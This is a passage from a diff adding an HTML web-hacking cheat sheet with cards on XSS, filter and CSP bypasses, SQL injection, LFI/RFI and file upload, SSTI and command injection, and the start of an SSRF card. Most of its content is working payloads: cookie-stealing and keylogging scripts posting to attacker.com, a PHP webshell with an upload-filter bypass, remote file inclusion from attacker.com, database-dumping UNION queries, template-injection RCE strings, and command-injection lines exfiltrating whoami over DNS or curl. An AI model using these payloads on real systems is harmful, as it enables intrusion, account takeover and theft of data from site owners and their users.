+      <a class="sidebar-link" href="#ssrf"><span class="num">06</span>SSRF</a>
+      <a class="sidebar-link" href="#csrf"><span class="num">07</span>CSRF &amp; Open Redirect</a>
+    </aside>
+
+    <!-- CONTENT -->
+    <main class="content">
+
+      <!-- ══ CARD 1: XSS ══ -->
+      <article class="vuln-card" id="xss">
+        <div class="card-header">
+          <div class="card-num">01</div>
+          <div class="card-title-block">
+            <div class="card-title">Cross-Site Scripting (XSS)</div>
+            <div class="card-subtitle">Stored · Reflected · DOM-Based</div>
+          </div>
+          <span class="severity-badge sev-high">⚠ HIGH</span>
+        </div>
+        <div class="card-body">
+          <div class="tabs">
+            <button class="tab-btn active" onclick="switchTab(this,'xss-explain')">📖 Explain</button>
+            <button class="tab-btn" onclick="switchTab(this,'xss-types')">🗂 Types</button>
+            <button class="tab-btn" onclick="switchTab(this,'xss-payloads')">💉 Payloads</button>
+            <button class="tab-btn" onclick="switchTab(this,'xss-tools')">🛠 Tools &amp; Tips</button>
+          </div>
+
+          <div class="tab-pane active" id="xss-explain">
+            <div class="explain-simple">
+              <strong>🟢 Simple Explanation (Non-Tech)</strong>
+              Imagine you write something in a website's comment box — and that comment is visible to everyone. Now if
+              someone puts malicious code there instead of a normal comment, that code will run in every visitor's
+              browser. It's like someone putting a fake notice on a store's bulletin board and everyone trusting it as
+              real.
+            </div>
+            <div class="explain-tech">
+              <strong>🔵 Technical Explanation</strong>
+              XSS is a client-side injection vulnerability where an attacker injects malicious JavaScript code that
+              executes in the victim's browser. It is listed in the OWASP Top 10 and is commonly used for session
+              hijacking, credential theft, and website defacement.
+            </div>
+            <div class="section-label">Attack Flow</div>
+            <div class="flow-wrap">
+              <div class="flow-step">Attacker injects script</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step">Server stores/reflects it</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step">Victim opens page</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step">Script runs in victim's browser</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step highlight">Cookie/Session Stolen 🎯</div>
+            </div>
+          </div>
+
+          <div class="tab-pane" id="xss-types">
+            <div class="section-label">XSS Types</div>
+            <div class="types-grid">
+              <div class="type-pill">
+                <div class="type-name">🗄 Stored XSS</div>
+                <div class="type-desc">Gets saved in the server's database. The most dangerous type — all visitors who
+                  load the page are affected. Commonly found in comment sections and profile fields.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">↩ Reflected XSS</div>
+                <div class="type-desc">Injected through a URL parameter. The attacker sends the victim a crafted link.
+                  The server reflects the payload back and the browser executes it.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">🌐 DOM-Based XSS</div>
+                <div class="type-desc">The server is not involved — JavaScript itself modifies the DOM unsafely. Found
+                  in sinks like <code>innerHTML</code> and <code>document.write</code>.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">🔕 Blind XSS</div>
+                <div class="type-desc">The attacker doesn't see immediate results. The payload triggers later when an
+                  admin views a log panel or dashboard. Use XSS Hunter for this.</div>
+              </div>
+            </div>
+            <div class="scenario-box">
+              <h4>🎯 Real-World Example</h4>
+              <p><strong>Target:</strong> A website's search bar or contact form.</p>
+              <p><strong>Scenario:</strong> You search for <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> — if an
+                alert box appears, XSS is confirmed! Then you can steal cookies:
+                <code>&lt;script&gt;document.location='https://evil.com/?c='+document.cookie&lt;/script&gt;</code>
+              </p>
+            </div>
+          </div>
+
+          <div class="tab-pane" id="xss-payloads">
+            <div class="section-label">Payloads</div>
+            <table class="payload-table">
+              <tr>
+                <th>Payload</th>
+                <th>Type</th>
+                <th>Use Case</th>
+              </tr>
+              <tr>
+                <td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td>
+                <td>Basic</td>
+                <td>Proof of Concept</td>
+              </tr>
+              <tr>
+                <td><code>&lt;img src=x onerror=alert(1)&gt;</code></td>
+                <td>Event Handler</td>
+                <td>When &lt;script&gt; is filtered</td>
+              </tr>
+              <tr>
+                <td><code>&lt;svg onload=alert(1)&gt;</code></td>
+                <td>SVG</td>
+                <td>HTML context bypass</td>
+              </tr>
+              <tr>
+                <td><code>javascript:alert(1)</code></td>
+                <td>URI</td>
+                <td>href / src attributes</td>
+              </tr>
+              <tr>
+                <td><code>&lt;body onload=alert(1)&gt;</code></td>
+                <td>Event</td>
+                <td>Stored XSS</td>
+              </tr>
+              <tr>
+                <td><code>"&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td>
+                <td>Breakout</td>
+                <td>Break out of attribute</td>
+              </tr>
+            </table>
+            <div class="section-label">Cookie Stealer Payload</div>
+            <div class="code-block">
+              <span class="code-label">PAYLOAD</span>
+              <span class="c-comment">// Steal cookies and send them to attacker's server</span>
+              <span class="c-tag">&lt;script&gt;</span>
+              <span class="c-keyword">fetch</span>(<span class="c-string">'https://attacker.com/steal?c='</span> +
+              document.cookie);
+              <span class="c-tag">&lt;/script&gt;</span>
+
+              <span class="c-comment">// Keylogger via XSS</span>
+              <span class="c-tag">&lt;script&gt;</span>
+              document.onkeypress = <span class="c-keyword">e</span> =&gt; fetch(<span
+                class="c-string">'https://attacker.com/log?k='</span>+e.key);
+              <span class="c-tag">&lt;/script&gt;</span>
+            </div>
+          </div>
+
+          <div class="tab-pane" id="xss-tools">
+            <div class="section-label">Tools</div>
+            <div class="tools-grid">
+              <span class="tool-badge web"><span></span>XSS Hunter</span>
+              <span class="tool-badge proxy"><span></span>Burp Suite</span>
+              <span class="tool-badge scan"><span></span>Dalfox</span>
+              <span class="tool-badge auto"><span></span>XSStrike</span>
+              <span class="tool-badge ext"><span></span>DOMLogger++</span>
+              <span class="tool-badge osint"><span></span>Kxss</span>
+            </div>
+            <div class="section-label">Pro Tips</div>
+            <div class="tips-grid">
+              <div class="tip-box tip-green"><span class="tip-icon">✅</span>
+                <div><strong>WAF Bypass</strong>Try mixed case like <code>&lt;ScRiPt&gt;</code> or use HTML entities:
+                  <code>&amp;lt;script&amp;gt;</code>
+                </div>
+              </div>
+              <div class="tip-box tip-blue"><span class="tip-icon">💡</span>
+                <div><strong>DOM Sink Hunting</strong>Search the browser console for <code>innerHTML</code>,
+                  <code>eval()</code>, and <code>document.write</code> to find vulnerable sinks.
+                </div>
+              </div>
+              <div class="tip-box tip-orange"><span class="tip-icon">🎯</span>
+                <div><strong>Blind XSS</strong>Insert an XSS Hunter payload and wait for admin actions — you'll get a
+                  notification when it triggers.</div>
+              </div>
+              <div class="tip-box tip-purple"><span class="tip-icon">🔍</span>
+                <div><strong>Recon Tip</strong>Look for <code>location.hash</code> and <code>postMessage</code> sinks
+                  inside JavaScript files.</div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </article>
+
+      <!-- ══ CARD 2: ADVANCED XSS ══ -->
+      <article class="vuln-card" id="adv-xss">
+        <div class="card-header">
+          <div class="card-num">02</div>
+          <div class="card-title-block">
+            <div class="card-title">Advanced XSS Bypasses</div>
+            <div class="card-subtitle">WAF Evasion · CSP Bypass · Filter Bypass Techniques</div>
+          </div>
+          <span class="severity-badge sev-critical">🔴 CRITICAL</span>
+        </div>
+        <div class="card-body">
+          <div class="tabs">
+            <button class="tab-btn active" onclick="switchTab(this,'axss-explain')">📖 Explain</button>
+            <button class="tab-btn" onclick="switchTab(this,'axss-payloads')">💉 Bypass Payloads</button>
+            <button class="tab-btn" onclick="switchTab(this,'axss-tips')">🛠 Tips</button>
+          </div>
+
+          <div class="tab-pane active" id="axss-explain">
+            <div class="explain-simple">
+              <strong>🟢 Simple Explanation</strong>
+              Think of a building with a security guard (WAF) who doesn't let known criminals in. So the criminal
+              changes their disguise — different name, different clothes. In Advanced XSS, we "disguise" our payloads so
+              they can bypass the security filters.
+            </div>
+            <div class="explain-tech">
+              <strong>🔵 Technical Explanation</strong>
+              Web Application Firewalls (WAF) and input sanitizers block common XSS strings. Advanced techniques use
+              encoding, alternative event handlers, protocol handlers, mutation-based XSS, and abuse CSP
+              misconfigurations to get past these defenses.
+            </div>
+            <div class="section-label">CSP Bypass Concept</div>
+            <div class="flow-wrap">
+              <div class="flow-step">CSP header is set</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step">Check allowed sources</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step">Find a JSONP endpoint</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step highlight">CSP Bypassed! 🎯</div>
+            </div>
+          </div>
+
+          <div class="tab-pane" id="axss-payloads">
+            <div class="section-label">WAF/Filter Bypass Payloads</div>
+            <div class="code-block">
+              <span class="code-label">BYPASS PAYLOADS</span>
+              <span class="c-comment">// Case variation</span>
+              &lt;<span class="c-tag">ScRiPt</span>&gt;alert(1)&lt;/<span class="c-tag">ScRiPt</span>&gt;
+
+              <span class="c-comment">// Null byte injection</span>
+              &lt;<span class="c-tag">scr</span><span class="c-alert">\x00</span><span
+                class="c-tag">ipt</span>&gt;alert(1)&lt;/<span class="c-tag">script</span>&gt;
+
+              <span class="c-comment">// Unicode encoding</span>
+              &lt;<span class="c-tag">script</span>&gt;\u0061\u006C\u0065\u0072\u0074(1)&lt;/<span
+                class="c-tag">script</span>&gt;
+
+              <span class="c-comment">// HTML entity encoding</span>
+              &lt;<span class="c-tag">img</span> <span class="c-attr">src</span>=<span class="c-value">x</span> <span
+                class="c-attr">onerror</span>=<span
+                class="c-value">&amp;#97;&amp;#108;&amp;#101;&amp;#114;&amp;#116;(1)</span>&gt;
+
+              <span class="c-comment">// Template literals (inside JS context)</span>
+              `${alert(1)}`
+
+              <span class="c-comment">// fromCharCode bypass</span>
+              &lt;<span class="c-tag">script</span>&gt;eval(String.fromCharCode(97,108,101,114,116,40,49,41))&lt;/<span
+                class="c-tag">script</span>&gt;
+
+              <span class="c-comment">// Polyglot (works in multiple contexts)</span>
+              jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A
+            </div>
+            <div class="section-label">CSP Bypass via JSONP</div>
+            <div class="code-block">
+              <span class="code-label">CSP BYPASS</span>
+              <span class="c-comment">// If googleapis.com is allowed in the CSP</span>
+              &lt;<span class="c-tag">script</span> <span class="c-attr">src</span>=<span
+                class="c-value">"https://accounts.google.com/o/oauth2/revoke?callback=alert(1)"</span>&gt;&lt;/<span
+                class="c-tag">script</span>&gt;
+
+              <span class="c-comment">// Angular template injection (if ng-app is in CSP allowed sources)</span>
+              {{constructor.constructor('alert(1)')()}}
+            </div>
+          </div>
+
+          <div class="tab-pane" id="axss-tips">
+            <div class="section-label">Advanced Tips &amp; Tricks</div>
+            <div class="tips-grid">
+              <div class="tip-box tip-red"><span class="tip-icon">🔴</span>
+                <div><strong>Mutation XSS (mXSS)</strong>The browser's DOM parser can "mutate" certain strings — safe
+                  input inside innerHTML can become unsafe after parsing.</div>
+              </div>
+              <div class="tip-box tip-blue"><span class="tip-icon">🔵</span>
+                <div><strong>CSP Analyzer</strong>Paste the CSP header into csp-evaluator.withgoogle.com — it will
+                  identify weaknesses automatically.</div>
+              </div>
+              <div class="tip-box tip-green"><span class="tip-icon">🟢</span>
+                <div><strong>XSS via SVG Upload</strong>Upload an .svg file containing a script tag through an image
+                  upload field — many apps will execute it.</div>
+              </div>
+              <div class="tip-box tip-purple"><span class="tip-icon">⚡</span>
+                <div><strong>Prototype Pollution → XSS</strong>Pollute the JS object prototype so the app itself makes
+                  an unsafe innerHTML call.</div>
+              </div>
+            </div>
+            <div class="tools-grid">
+              <span class="tool-badge proxy"><span></span>Burp Suite Pro</span>
+              <span class="tool-badge auto"><span></span>XSStrike</span>
+              <span class="tool-badge web"><span></span>CSP Evaluator</span>
+              <span class="tool-badge scan"><span></span>Gxss</span>
+              <span class="tool-badge ext"><span></span>DOM Invader</span>
+            </div>
+          </div>
+        </div>
+      </article>
+
+      <!-- ══ CARD 3: SQLi ══ -->
+      <article class="vuln-card" id="sqli">
+        <div class="card-header">
+          <div class="card-num">03</div>
+          <div class="card-title-block">
+            <div class="card-title">SQL Injection &amp; Blind SQLi</div>
+            <div class="card-subtitle">In-Band · Blind · Time-Based · Out-of-Band</div>
+          </div>
+          <span class="severity-badge sev-critical">🔴 CRITICAL</span>
+        </div>
+        <div class="card-body">
+          <div class="tabs">
+            <button class="tab-btn active" onclick="switchTab(this,'sqli-explain')">📖 Explain</button>
+            <button class="tab-btn" onclick="switchTab(this,'sqli-types')">🗂 Types</button>
+            <button class="tab-btn" onclick="switchTab(this,'sqli-payloads')">💉 Payloads</button>
+            <button class="tab-btn" onclick="switchTab(this,'sqli-tools')">🛠 Tools &amp; Tips</button>
+          </div>
+
+          <div class="tab-pane active" id="sqli-explain">
+            <div class="explain-simple">
+              <strong>🟢 Simple Explanation</strong>
+              Imagine telling a bank teller: "Give me John's account info — and while you're at it, give me everyone
+              else's info too." If the teller processes both requests together without questioning, that's a problem.
+              SQL Injection works exactly like this — you sneak extra commands into a database query.
+            </div>
+            <div class="explain-tech">
+              <strong>🔵 Technical Explanation</strong>
+              SQL Injection occurs when user input isn't properly sanitized and gets directly concatenated into a
+              database query. The attacker can inject malicious SQL code to bypass authentication, dump data, read/write
+              files, or even execute OS commands on the server.
+            </div>
+            <div class="flow-wrap">
+              <div class="flow-step">Test input field: put <code>'</code></div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step">Error or behavior change?</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step">Find column count</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step">UNION/Blind exploit</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step highlight">Database Dumped 🎯</div>
+            </div>
+          </div>
+
+          <div class="tab-pane" id="sqli-types">
+            <div class="types-grid">
+              <div class="type-pill">
+                <div class="type-name">📢 In-Band (Error)</div>
+                <div class="type-desc">Database errors appear directly in the response. The easiest to exploit — reveals
+                  column info and table names right away.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">🔗 UNION-Based</div>
+                <div class="type-desc">Use UNION SELECT to extract data from other tables. The column count must match
+                  the original query.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">🔕 Boolean-Based Blind</div>
+                <div class="type-desc">Analyze the response for TRUE/FALSE differences. No error is shown, but the
+                  behavior changes based on your condition.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">⏱ Time-Based Blind</div>
+                <div class="type-desc">Use <code>SLEEP()</code> or <code>BENCHMARK()</code> to check if the response is
+                  delayed. If it is, the query is injectable.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">📡 Out-of-Band</div>
+                <div class="type-desc">Send DNS/HTTP requests to an external server. Use Burp Collaborator to confirm.
+                  Great for bypassing firewalls.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">🗂 Second-Order</div>
+                <div class="type-desc">Input is stored first, then used later in an unsafe query elsewhere. Often found
+                  in profile edit or admin views.</div>
+              </div>
+            </div>
+          </div>
+
+          <div class="tab-pane" id="sqli-payloads">
+            <div class="section-label">Detection Payloads</div>
+            <div class="code-block">
+              <span class="code-label">DETECTION</span>
+              <span class="c-comment">-- Basic test</span>
+              <span class="c-keyword">'</span> OR <span class="c-keyword">"</span> OR <span class="c-keyword">1'1</span>
+              OR <span class="c-keyword">1' --</span>
+
+              <span class="c-comment">-- Authentication bypass</span>
+              <span class="c-string">admin'--</span>
+              <span class="c-string">' OR 1=1--</span>
+              <span class="c-string">' OR '1'='1</span>
+              <span class="c-string">') OR ('1'='1</span>
+            </div>
+            <div class="section-label">UNION-Based Data Extraction</div>
+            <div class="code-block">
+              <span class="code-label">UNION BASED</span>
+              <span class="c-comment">-- Find column count</span>
+              <span class="c-keyword">ORDER BY</span> 1-- 2-- 3-- (when error occurs = column count found)
+
+              <span class="c-comment">-- Find visible columns</span>
+              <span class="c-keyword">UNION SELECT</span> NULL,NULL,NULL--
+
+              <span class="c-comment">-- Dump the database</span>
+              <span class="c-keyword">UNION SELECT</span> table_name,<span class="c-keyword">NULL</span> <span
+                class="c-keyword">FROM</span> information_schema.tables--
+              <span class="c-keyword">UNION SELECT</span> column_name,<span class="c-keyword">NULL</span> <span
+                class="c-keyword">FROM</span> information_schema.columns <span class="c-keyword">WHERE</span>
+              table_name=<span class="c-string">'users'</span>--
+              <span class="c-keyword">UNION SELECT</span> username,password <span class="c-keyword">FROM</span> users--
+            </div>
+            <div class="section-label">Blind SQLi (Time-Based)</div>
+            <div class="code-block">
+              <span class="code-label">BLIND / TIME-BASED</span>
+              <span class="c-comment">-- MySQL time-based (5 sec delay = vulnerable)</span>
+              <span class="c-string">' AND SLEEP(5)--</span>
+
+              <span class="c-comment">-- PostgreSQL</span>
+              <span class="c-string">'; SELECT pg_sleep(5)--</span>
+
+              <span class="c-comment">-- Boolean blind (first character of DB name)</span>
+              <span class="c-string">' AND SUBSTRING(database(),1,1)='a'--</span>
+            </div>
+          </div>
+
+          <div class="tab-pane" id="sqli-tools">
+            <div class="section-label">Tools</div>
+            <div class="tools-grid">
+              <span class="tool-badge auto"><span></span>SQLMap</span>
+              <span class="tool-badge proxy"><span></span>Burp Suite</span>
+              <span class="tool-badge web"><span></span>Havij</span>
+              <span class="tool-badge scan"><span></span>jSQL Injection</span>
+              <span class="tool-badge ext"><span></span>BBQSQL</span>
+            </div>
+            <div class="section-label">Pro Tips</div>
+            <div class="tips-grid">
+              <div class="tip-box tip-green"><span class="tip-icon">🟢</span>
+                <div><strong>SQLMap Quick
+                    Command</strong><code>sqlmap -u "http://target.com/page?id=1" --dbs --batch</code></div>
+              </div>
+              <div class="tip-box tip-orange"><span class="tip-icon">🟠</span>
+                <div><strong>WAF Bypass</strong>Use <code>--tamper=space2comment,between</code> in SQLMap to evade
+                  firewalls.</div>
+              </div>
+              <div class="tip-box tip-blue"><span class="tip-icon">🔵</span>
+                <div><strong>Second-Order Testing</strong>Put SQL injection payload during registration, then check if
+                  it triggers when editing your profile.</div>
+              </div>
+              <div class="tip-box tip-red"><span class="tip-icon">🔴</span>
+                <div><strong>RCE via SQLi</strong>On MySQL use <code>INTO OUTFILE</code>, on MSSQL use
+                  <code>xp_cmdshell</code> to run OS commands.
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </article>
+
+      <!-- ══ CARD 4: LFI/RFI ══ -->
+      <article class="vuln-card" id="lfi-rfi">
+        <div class="card-header">
+          <div class="card-num">04</div>
+          <div class="card-title-block">
+            <div class="card-title">LFI, RFI &amp; File Upload Attacks</div>
+            <div class="card-subtitle">Path Traversal · Remote Code Execution · Webshells</div>
+          </div>
+          <span class="severity-badge sev-critical">🔴 CRITICAL</span>
+        </div>
+        <div class="card-body">
+          <div class="tabs">
+            <button class="tab-btn active" onclick="switchTab(this,'lfi-explain')">📖 Explain</button>
+            <button class="tab-btn" onclick="switchTab(this,'lfi-payloads')">💉 Payloads</button>
+            <button class="tab-btn" onclick="switchTab(this,'lfi-tools')">🛠 Tools &amp; Tips</button>
+          </div>
+
+          <div class="tab-pane active" id="lfi-explain">
+            <div class="explain-simple">
+              <strong>🟢 Simple Explanation</strong>
+              Imagine you're given a key to Room 205 at a hotel. But you modify the key to open Room 101 (the manager's
+              office) — that's LFI. And RFI means telling the server to fetch and open a file from your own remote
+              server — giving you full control.
+            </div>
+            <div class="explain-tech">
+              <strong>🔵 Technical Explanation</strong>
+              LFI (Local File Inclusion): Manipulate a path parameter to read local server files (e.g.,
+              <code>/etc/passwd</code>). RFI (Remote File Inclusion): Include a PHP file from an external server to
+              achieve Remote Code Execution. File Upload: Bypass type validation to upload a webshell.
+            </div>
+            <div class="types-grid" style="margin-top:14px;">
+              <div class="type-pill">
+                <div class="type-name">📁 LFI</div>
+                <div class="type-desc">Read files from the local server — config files, credentials, /etc/passwd, etc.
+                </div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">🌐 RFI</div>
+                <div class="type-desc">Include a remote PHP file = RCE. Requires <code>allow_url_include=On</code> in
+                  the server config.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">📄 File Upload</div>
+                <div class="type-desc">Upload a malicious file. Common: PHP webshell, MIME type bypass, double extension
+                  tricks.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">🗂 Path Traversal</div>
+                <div class="type-desc">Use <code>../</code> to climb directories and access restricted files outside the
+                  web root.</div>
+              </div>
+            </div>
+          </div>
+
+          <div class="tab-pane" id="lfi-payloads">
+            <div class="section-label">LFI Payloads</div>
+            <div class="code-block">
+              <span class="code-label">LFI</span>
+              <span class="c-comment">// Basic LFI</span>
+              ?<span class="c-param">page</span>=../../../../etc/passwd
+              ?<span class="c-param">file</span>=../../../windows/win.ini
+
+              <span class="c-comment">// Null byte bypass (PHP &lt;5.3)</span>
+              ?<span class="c-param">page</span>=../../../../etc/passwd%00
+
+              <span class="c-comment">// URL encoding bypass</span>
+              ?<span class="c-param">page</span>=..%2F..%2F..%2Fetc%2Fpasswd
+
+              <span class="c-comment">// Double encoding</span>
+              ?<span class="c-param">page</span>=..%252F..%252Fetc%252Fpasswd
+
+              <span class="c-comment">// PHP Wrapper — read source code</span>
+              ?<span class="c-param">page</span>=php://filter/convert.base64-encode/resource=index.php
+
+              <span class="c-comment">// LFI → RCE via log poisoning</span>
+              <span class="c-comment">// Step 1: Inject PHP code in User-Agent header via curl</span>
+              <span class="c-comment">// Step 2: Include the Apache log file via LFI</span>
+              ?<span class="c-param">page</span>=/var/log/apache2/access.log
+            </div>
+            <div class="section-label">File Upload Webshell</div>
+            <div class="code-block">
+              <span class="code-label">WEBSHELL</span>
+              <span class="c-comment">// Simple PHP webshell</span>
+              <span class="c-tag">&lt;?php</span> <span class="c-keyword">system</span>(<span
+                class="c-param">$_GET</span>[<span class="c-string">'cmd'</span>]); <span class="c-tag">?&gt;</span>
+
+              <span class="c-comment">// MIME type bypass — file rename trick</span>
+              shell.php → shell.php.jpg → shell.pHp
+
+              <span class="c-comment">// Magic bytes bypass — add GIF header</span>
+              GIF89a;&lt;?php system($_GET['cmd']); ?&gt;
+              <span class="c-comment">// Save as: shell.php.gif</span>
+            </div>
+            <div class="section-label">RFI Payload</div>
+            <div class="code-block">
+              <span class="code-label">RFI</span>
+              ?<span class="c-param">page</span>=http://attacker.com/shell.txt
+
+              <span class="c-comment">// attacker.com/shell.txt content:</span>
+              <span class="c-tag">&lt;?php</span> <span class="c-keyword">system</span>(<span
+                class="c-param">$_GET</span>[<span class="c-string">'cmd'</span>]); <span class="c-tag">?&gt;</span>
+            </div>
+          </div>
+
+          <div class="tab-pane" id="lfi-tools">
+            <div class="section-label">Tools</div>
+            <div class="tools-grid">
+              <span class="tool-badge auto"><span></span>LFISuite</span>
+              <span class="tool-badge proxy"><span></span>Burp Suite</span>
+              <span class="tool-badge scan"><span></span>Kadimus</span>
+              <span class="tool-badge web"><span></span>dotdotpwn</span>
+              <span class="tool-badge ext"><span></span>Weevely</span>
+            </div>
+            <div class="section-label">Pro Tips</div>
+            <div class="tips-grid">
+              <div class="tip-box tip-green"><span class="tip-icon">💡</span>
+                <div><strong>LFI to RCE</strong>Convert LFI into RCE using log poisoning — inject PHP code into the
+                  User-Agent header first.</div>
+              </div>
+              <div class="tip-box tip-orange"><span class="tip-icon">📁</span>
+                <div><strong>Important Files</strong>Target these: <code>/etc/passwd</code>, <code>/etc/shadow</code>,
+                  <code>wp-config.php</code>, <code>.env</code>
+                </div>
+              </div>
+              <div class="tip-box tip-blue"><span class="tip-icon">🔵</span>
+                <div><strong>PHP Wrappers</strong>Try <code>php://input</code>, <code>data://</code>,
+                  <code>expect://</code> — multiple vectors exist for LFI bypass.
+                </div>
+              </div>
+              <div class="tip-box tip-red"><span class="tip-icon">🔴</span>
+                <div><strong>Upload Bypass</strong>Change Content-Type, use double extensions, or inject null bytes to
+                  bypass upload filters.</div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </article>
+
+      <!-- ══ CARD 5: SSTI/CMDi ══ -->
+      <article class="vuln-card" id="ssti">
+        <div class="card-header">
+          <div class="card-num">05</div>
+          <div class="card-title-block">
+            <div class="card-title">SSTI &amp; Command Injection</div>
+            <div class="card-subtitle">Server-Side Template Injection · OS Command Injection</div>
+          </div>
+          <span class="severity-badge sev-critical">🔴 CRITICAL</span>
+        </div>
+        <div class="card-body">
+          <div class="tabs">
+            <button class="tab-btn active" onclick="switchTab(this,'ssti-explain')">📖 Explain</button>
+            <button class="tab-btn" onclick="switchTab(this,'ssti-payloads')">💉 Payloads</button>
+            <button class="tab-btn" onclick="switchTab(this,'ssti-tools')">🛠 Tools &amp; Tips</button>
+          </div>
+
+          <div class="tab-pane active" id="ssti-explain">
+            <div class="explain-simple">
+              <strong>🟢 Simple Explanation (SSTI)</strong>
+              A website uses a template that says: "Hello {name}!" — You put code instead of a name, like
+              <code>{{7*7}}</code>. If the response shows 49, it means the server ran your code! From here you can
+              execute server commands.
+            </div>
+            <div class="explain-tech">
+              <strong>🔵 Technical Explanation</strong>
+              SSTI occurs when user input is directly rendered by a server-side template engine (Jinja2, Twig,
+              Freemarker). The attacker injects template syntax to execute server-side code — leading to RCE. In Command
+              Injection, OS commands are injected directly into system calls.
+            </div>
+            <div class="types-grid" style="margin-top:12px;">
+              <div class="type-pill">
+                <div class="type-name">🐍 Jinja2 (Python)</div>
+                <div class="type-desc">Found in Flask/Django templates. Leak config with <code>{{config}}</code>,
+                  escalate to full RCE.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">🌿 Twig (PHP)</div>
+                <div class="type-desc">Symfony framework. Exploit via <code>{{_self.env}}</code> to achieve code
+                  execution.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">☕ Freemarker (Java)</div>
+                <div class="type-desc">Use <code>${"freemarker.template.utility.Execute"?new()("id")}</code> for command
+                  execution.</div>
+              </div>
+              <div class="type-pill">
+                <div class="type-name">💻 Command Injection</div>
+                <div class="type-desc">Inject OS commands directly. Ping fields, DNS lookups, and URL fetchers are prime
+                  targets.</div>
+              </div>
+            </div>
+          </div>
+
+          <div class="tab-pane" id="ssti-payloads">
+            <div class="section-label">SSTI Detection &amp; Exploitation</div>
+            <div class="code-block">
+              <span class="code-label">SSTI PAYLOADS</span>
+              <span class="c-comment">// Detection — test with these</span>
+              <span class="c-string">{{7*7}}</span> → Got 49? → Jinja2/Twig
+              <span class="c-string">${7*7}</span> → Got 49? → Freemarker / EL
+              <span class="c-string">#{7*7}</span> → Got 49? → Ruby ERB
+              <span class="c-string">*{7*7}</span> → Got 49? → Spring (Java)
+
+              <span class="c-comment">// Jinja2 → RCE (Flask)</span>
+              <span
+                class="c-string">{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}</span>
+
+              <span class="c-comment">// Simpler Jinja2 RCE</span>
+              <span class="c-string">{{
+                self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read() }}</span>
+
+              <span class="c-comment">// Twig (PHP) RCE</span>
+              <span
+                class="c-string">{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}</span>
+
+              <span class="c-comment">// Freemarker RCE</span>
+              <span class="c-string">${"freemarker.template.utility.Execute"?new()("cat /etc/passwd")}</span>
+            </div>
+            <div class="section-label">Command Injection Payloads</div>
+            <div class="code-block">
+              <span class="code-label">OS COMMAND INJECTION</span>
+              <span class="c-comment">// Chaining operators</span>
+              127.0.0.1<span class="c-alert">;</span> id
+              127.0.0.1<span class="c-alert">&&</span> cat /etc/passwd
+              127.0.0.1<span class="c-alert">||</span> whoami
+              127.0.0.1<span class="c-alert">|</span> ls
+
+              <span class="c-comment">// Newline injection</span>
+              127.0.0.1%0a whoami
+
+              <span class="c-comment">// Backtick command substitution</span>
+              ping `whoami`.attacker.com
+
+              <span class="c-comment">// Blind CMDi — Out-of-Band via DNS</span>
+              ; nslookup $(whoami).attacker.com
+            </div>
+          </div>
+
+          <div class="tab-pane" id="ssti-tools">
+            <div class="section-label">Tools</div>
+            <div class="tools-grid">
+              <span class="tool-badge auto"><span></span>tplmap</span>
+              <span class="tool-badge proxy"><span></span>Burp Suite</span>
+              <span class="tool-badge scan"><span></span>Commix</span>
+              <span class="tool-badge web"><span></span>SSTImap</span>
+            </div>
+            <div class="section-label">Pro Tips</div>
+            <div class="tips-grid">
+              <div class="tip-box tip-green"><span class="tip-icon">🟢</span>
+                <div><strong>Auto Exploit</strong><code>tplmap -u "http://target.com/?name=*"</code> — auto detects the
+                  template engine.</div>
+              </div>
+              <div class="tip-box tip-blue"><span class="tip-icon">💡</span>
+                <div><strong>Blind CMDi</strong>Use Out-of-Band via Burp Collaborator:
+                  <code>; curl burpcollaborator.net/$(whoami)</code>
+                </div>
+              </div>
+              <div class="tip-box tip-orange"><span class="tip-icon">🎯</span>
+                <div><strong>Where to Test</strong>Name fields, error messages, email templates, custom 404 pages — all
+                  are prime SSTI targets.</div>
+              </div>
+              <div class="tip-box tip-purple"><span class="tip-icon">🚀</span>
+                <div><strong>Commix CMDi</strong><code>commix --url="http://target/?ip=INJECT_HERE"</code> for automated
+                  exploitation.</div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </article>
+
+      <!-- ══ CARD 6: SSRF ══ -->
+      <article class="vuln-card" id="ssrf">
+        <div class="card-header">
+          <div class="card-num">06</div>
+          <div class="card-title-block">
+            <div class="card-title">SSRF &amp; Cloud Exploits</div>
+            <div class="card-subtitle">Server-Side Request Forgery · AWS Metadata Attacks · IMDS</div>
+          </div>
+          <span class="severity-badge sev-critical">🔴 CRITICAL</span>
+        </div>
+        <div class="card-body">
+          <div class="tabs">
+            <button class="tab-btn active" onclick="switchTab(this,'ssrf-explain')">📖 Explain</button>
+            <button class="tab-btn" onclick="switchTab(this,'ssrf-payloads')">💉 Payloads</button>
